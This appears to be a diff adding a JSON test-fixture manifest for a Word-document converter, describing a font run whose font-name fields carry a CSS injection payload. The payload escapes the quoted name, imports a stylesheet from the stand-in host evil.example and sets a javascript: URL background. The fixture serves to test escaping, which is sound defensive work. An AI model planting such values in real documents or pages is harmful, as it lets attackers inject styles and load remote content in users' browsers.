@@ -1,0 +1,23 @@
+{
+  "id": "FONT-09",
+  "file": "font-name-css-injection.docx",
+  "variable": "font name contains quotes, semicolon, @import and url() CSS injection",
+  "layer": "L3",
+  "profile": null,
+  "generatedBy": "scripts/make-fixtures.mjs",
+  "objects": {
+    "evil-font-run": {
+      "sourceObjectId": "evil-font-run",
+      "part": "word/document.xml",
+      "paraIndex": 0,
+      "runIndex": 0,
+      "text": "EscapedFamily",
+      "rPrFingerprint": {
+        "directRpr": true,
+        "rFonts.ascii": "x\"; color:red;}@import url(https://evil.example/);body{background:url(javascript:alert(1))}/*",
+        "rFonts.hAnsi": "x\"; color:red;}@import url(https://evil.example/);body{background:url(javascript:alert(1))}/*",
+        "sz.val": "24"
+      }
+    }
+  }
+}
